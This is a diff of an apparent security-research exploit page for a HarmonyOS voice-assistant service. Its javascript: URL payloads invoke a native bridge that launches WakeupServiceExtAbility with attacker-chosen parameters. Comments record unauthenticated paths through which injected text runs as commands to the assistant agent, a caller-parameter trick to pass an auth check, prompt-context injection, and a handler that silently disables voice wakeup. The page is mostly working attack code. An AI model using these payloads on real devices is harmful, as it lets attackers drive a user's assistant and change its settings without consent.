@@ -61,23 +61,28 @@
 
 <h3>H WakeupServiceExtAbility（launch_type 可控，20+ 唤醒类型）</h3>
 <p class="note">
-  <code>WakeupRequestHandler.createHandler(launch_type)</code> 完全由攻击者控制 → 可触发 20+ 个唤醒 handler。<br>
-  <b>H1</b>：<code>InputHandler</code> 写入 <code>AppStorage['inputWakeupValue'] = contact_name</code>（已实锤）+ 唤醒窗口显示；<br>
-  消费方 <code>HalfPage.handleWakeupParams()</code>（<code>:2181</code> <code>startFormRequest</code>）受 UI 动画/拖拽场景限制，<b>当前不可达</b>。<br>
-  <b>H7</b>：<code>AiComponentHandler</code> 的 <code>want.parameters.text</code> <b>直接作为 Agent 输入</b>（<code>halfAgentParam.data</code>），<br>
-  <code>startupOptions.startupMode='hidePanel'</code> → <code>showPanel=false</code> + <code>startVoiceRecognize</code>。<br>
-  <b>H8</b>：<code>SilentUpgradeHandler</code> <b>无任何 UI/状态门控</b> —— 关闭语音唤醒 + 取消注册 + 触发升级通知。<br>
-  <b>排查</b>：<code>hdc shell "hilog -x" | Select-String "checkAbilityCanLaunch|wakeupByAiComponent|setVoiceEnable|publishUpgradeNotification|curAccompanied|startVoiceRecognize"</code>
+  <code>WakeupRequestHandler.createHandler(launch_type)</code>（<code>WakeupRequestHandler.ets:224-289</code>）完全由攻击者控制。<br>
+  <b>H1/H2 🔴🔴 <code>duolaWakeup</code></b>（注意 <b>camelCase</b>，不是 <code>duola_wakeup</code>）：<code>DuolaHandler.ets:232/266/288</code> 直接
+  <code>kitModel.startRecognizeWithText(XIAOYI_AGENT_ID, duolaText, true, duolaPromptId, {...})</code>，<br>
+  <b>无 <code>checkAuth</code> / 无 <code>inAppWakeUpBundleName</code> / 无 caller 校验</b>。门控仅：隐私+小艺服务已同意、窗口非预加载、
+  <code>duolaActionName</code> 不设、<code>agentId</code> 不设（否则进 Jarvis 分支）。<br>
+  <b>H3/H4 🔴🔴 <code>celia_inputmethod</code></b>：<code>CeliaInputMethodHandler.ets:61</code> 半屏活跃时直接
+  <code>startRecognizeWithText(agentId, showText, ...)</code>；<br>
+  否则写 <code>AppStorage['celiaImeParam']</code> → <code>HalfPage60.ets:3328</code> <code>recognizeWithText(showText)</code>。同样无 auth。<br>
+  <b>H5/H6 <code>ai_component</code>（对照）</b>：<code>text</code> 需过 <code>OnAppAgentUtils.checkAuth</code>（<code>:167-192</code>），要求
+  <code>inAppWakeUpBundleName === com.huawei.hmos.vassistant</code>，<b>当前被拦</b> → 只出半屏 + 收音，不执行 query。<br>
+  <b>H7</b> <code>voice_wakeup</code> / <b>H8</b> <code>update_event</code> / <b>H9</b> <code>input_wakeup</code>：仅窗口/状态变更，无 query 通道。<br>
+  <b>排查</b>：<code>hdc shell "hilog -x" | Select-String "duolaWakeup|startRecognizeWithText|notifyScbBarWakeup|celiaImeParam|onapp checkAuth|OnApp auth failed"</code>
 </p>
-<a id="h1" href="#" class="key">H1 输入唤醒（已部分验证）</a>
-<a id="h2" href="#" class="key">H2 语音唤醒（5 参数可控）</a>
-<a id="h3" href="#">H3 全屏到 Agent 唤醒</a>
-<a id="h4" href="#">H4 小艺输入法唤醒</a>
-<a id="h5" href="#">H5 电源键唤醒</a>
-<a id="h6" href="#">H6 AI 控件唤醒（基础）</a>
-<a id="h7" href="#" class="key">H7 ai_component + text（Agent 输入）</a>
-<a id="h8" href="#" class="key">H8 silent_upgrade（无门控）</a>
-<a id="h9" href="#" class="key">H9 ai_component + 启动录音</a>
+<a id="h1" href="#" class="key">H1 🔴🔴 duolaWakeup + duolaText（指令执行）</a>
+<a id="h2" href="#" class="key">H2 🔴🔴 duolaWakeup + promptId/actionParams</a>
+<a id="h3" href="#" class="key">H3 🔴🔴 celia_inputmethod + showText</a>
+<a id="h4" href="#" class="key">H4 🔴 celia_inputmethod + promptText</a>
+<a id="h5" href="#">H5 ai_component + text（对照，被 checkAuth 拦）</a>
+<a id="h6" href="#">H6 ai_component + 录音（对照）</a>
+<a id="h7" href="#">H7 voice_wakeup（纯收音）</a>
+<a id="h8" href="#" class="key">H8 update_event（关闭语音唤醒）</a>
+<a id="h9" href="#">H9 input_wakeup（AppStorage 污染）</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -197,44 +202,57 @@ var T = {
     + ',' + codes('cct') + ')',
 
   // ===== H WakeupServiceExtAbility =====
-  // H1 InputHandler：contact_name 写入 AppStorage['inputWakeupValue']（已实锤）+ 唤醒窗口显示
-  //   消费方 HalfPage.handleWakeupParams():2181 startFormRequest 受 UI 动画/拖拽场景限制，当前不可达
+  // H1 🔴🔴 DuolaHandler：duolaText → startRecognizeWithText(XIAOYI_AGENT_ID, duolaText, true, ...)（DuolaHandler.ets:232/266/288）
+  //   无 checkAuth / 无 inAppWakeUpBundleName / 无 caller 校验
+  //   门控：隐私 + 小艺服务已同意、窗口非预加载、duolaActionName 不设（跳过云查询与 action switch）、agentId 不设（非 Jarvis）
+  //   非半屏活跃 + 非全屏栈顶 → DuolaHandler.ets:276-293 notifyScbBarWakeup + setTimeout(2000) 执行
   h1: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'input_wakeup', contact_name: 'CLOUDXLAB_ATTACK_MARKER' }))
+    + codes(svcParam('WakeupServiceExtAbility', {
+        launch_type: 'duolaWakeup',
+        duolaText: '现在几点',
+        duolaPromptId: '',
+        duolaActionParams: '',
+        duolaIsSecondConfirm: false
+      }))
     + ',' + codes('cct') + ')',
-  // H2 VoiceHandler：5 个参数可控
+  // H2 🔴🔴 同上，附加 promptId / actionParams / isSecondConfirm 上下文注入
   h2: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
     + codes(svcParam('WakeupServiceExtAbility', {
-        launch_type: 'voice_wakeup',
-        wakeupStage: 'WAKEUP_LONG_TAKE_ANIM_LEVEL_ONE',
-        wakeupTypeStage: 'WAKEUP_VERSION_2D',
-        voiceOneshotSupport: true,
-        deviceConfig: '{}'
+        launch_type: 'duolaWakeup',
+        duolaText: '打开设置',
+        duolaPromptId: 'CLOUDXLAB_PROMPT_ID',
+        duolaActionParams: '{"CLOUDXLAB_MARKER":"1"}',
+        duolaIsSecondConfirm: true
       }))
     + ',' + codes('cct') + ')',
+  // H3 🔴🔴 CeliaInputMethodHandler：半屏活跃 → :61 直接 startRecognizeWithText(agentId, showText, true, undefined, {promptText})
+  //   否则写 AppStorage['celiaImeParam'] → HalfPage60.ets:3328 recognizeWithText(showText, undefined, undefined, promptText)
+  //   同样无 checkAuth；agentId 可指定任意智能体
   h3: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'full_to_agent_wakeup' }))
+    + codes(svcParam('WakeupServiceExtAbility', {
+        launch_type: 'celia_inputmethod',
+        agentId: '1',
+        showText: '现在几点',
+        promptText: ''
+      }))
     + ',' + codes('cct') + ')',
+  // H4 🔴 同上，promptText 注入（作为云侧 prompt 上下文）
   h4: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'celia_inputmethod' }))
+    + codes(svcParam('WakeupServiceExtAbility', {
+        launch_type: 'celia_inputmethod',
+        agentId: '1',
+        showText: '打开设置',
+        promptText: 'CLOUDXLAB_PROMPT_INJECT'
+      }))
     + ',' + codes('cct') + ')',
-  h5: 'javascript:document.write(111);'
-    + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'power_key' }))
-    + ',' + codes('cct') + ')',
-  h6: 'javascript:document.write(111);'
-    + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'ai_component' }))
-    + ',' + codes('cct') + ')',
-
-  // H7 🔴🔴 AiComponentHandler：wakeupStage=wakeup_long_take_anim → want.parameters.text 作为 Agent 输入（halfAgentParam.data）
+  // H5 🟠 对照：AiComponentHandler + text，需过 OnAppAgentUtils.checkAuth（当前被拦 → 仅半屏+收音）
   //   startupMode 必须为 number（AiComponentHandler.ets:132 用 === 比 1/2）
-  //   ohos.aafwk.param.caller* 注入 → AiComponentHandler.ets:218 写 inAppWakeUpBundleName → OnAppAgentUtils.checkAuth 通过
-  h7: 'javascript:document.write(111);'
+  //   ohos.aafwk.param.caller* 注入 → AiComponentHandler.ets:218 写 inAppWakeUpBundleName
+  h5: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
     + codes(svcParam('WakeupServiceExtAbility', {
         launch_type: 'ai_component',
@@ -249,15 +267,8 @@ var T = {
         startupOptions: { startupMode: 1, isRecording: false }
       }))
     + ',' + codes('cct') + ')',
-
-  // H8 🔴 SilentUpgradeHandler：无任何 UI/状态门控，关闭语音唤醒 + 取消注册 + 触发升级通知
-  h8: 'javascript:document.write(111);'
-    + 'window._localWebNative.openH5UrlByHwBrowser('
-    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'silent_upgrade' }))
-    + ',' + codes('cct') + ')',
-
-  // H9 🔴 AiComponentHandler + 启动录音（startVoiceRecognize）
-  h9: 'javascript:document.write(111);'
+  // H6 🟠 对照：ai_component + isRecording=true → HalfPage60.ets:3287 startRecognize()（纯收音）
+  h6: 'javascript:document.write(111);'
     + 'window._localWebNative.openH5UrlByHwBrowser('
     + codes(svcParam('WakeupServiceExtAbility', {
         launch_type: 'ai_component',
@@ -271,6 +282,28 @@ var T = {
         'ohos.aafwk.param.callerBundleName': SELF,
         startupOptions: { startupMode: 1, isRecording: true }
       }))
+    + ',' + codes('cct') + ')',
+  // H7 ⚪ VoiceHandler：仅 selectWindowToShow 纯收音，无 query 通道（wakeupStage 枚举值均为小写）
+  h7: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', {
+        launch_type: 'voice_wakeup',
+        wakeupStage: 'wakeup_long_take_anim',
+        wakeupTypeStage: '',
+        voiceOneshotSupport: true,
+        deviceConfig: '{}'
+      }))
+    + ',' + codes('cct') + ')',
+  // H8 🟠 SilentUpgradeHandler：LaunchType.SILENT_UPGRADE 实际值为 'update_event'（AppConstants.ts:807）
+  //   无任何 UI/状态门控 → 关闭语音唤醒 + 取消注册 + 触发升级通知
+  h8: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'update_event' }))
+    + ',' + codes('cct') + ')',
+  // H9 🟠 InputHandler：contact_name 写入 AppStorage['inputWakeupValue']（已实锤）+ 唤醒窗口显示
+  h9: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(svcParam('WakeupServiceExtAbility', { launch_type: 'input_wakeup', contact_name: 'CLOUDXLAB_ATTACK_MARKER' }))
     + ',' + codes('cct') + ')',
 
   // ===== D 已验证核心用例 =====
